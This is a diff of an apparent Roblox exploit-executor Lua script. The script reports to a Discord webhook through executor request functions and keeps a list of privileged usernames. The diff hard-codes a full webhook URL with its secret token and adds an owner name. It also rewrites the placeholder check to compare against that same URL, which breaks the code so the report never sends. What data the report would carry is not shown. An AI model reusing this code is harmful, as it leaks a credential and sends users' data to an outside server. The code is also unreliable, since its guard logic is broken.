@@ -10,11 +10,11 @@ local StarterGui = game:GetService("StarterGui")
 local LocalPlayer = Players.LocalPlayer
 
 local HttpService = game:GetService("HttpService")
-local WEBHOOK_URL = "COLE_SUA_URL_DO_WEBHOOK_AQUI"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1588225508993138688/kQDaLl2bBTGLE_4zk6wAeOfdywSmR79WKzf4OC0cPPadQ5NVmlPu0evCAUe9CODvrPn6"
 
 local function avisarDiscord()
     local req = (syn and syn.request) or (http and http.request) or http_request or request
-    if not req or WEBHOOK_URL == "COLE_SUA_URL_DO_WEBHOOK_AQUI" then return end
+    if not req or WEBHOOK_URL == "https://discord.com/api/webhooks/1588225508993138688/kQDaLl2bBTGLE_4zk6wAeOfdywSmR79WKzf4OC0cPPadQ5NVmlPu0evCAUe9CODvrPn6" then return end
 
     local payload = {
         ["embeds"] = {{
@@ -41,7 +41,7 @@ avisarDiscord()
 
 local Donos = { 
     ["guyscript89702"] = true, 
-    ["titobloxbaconzito"] = true, 
+    ["poathecat123"] = true, 
 }
 
 local UsuariosTacito = {
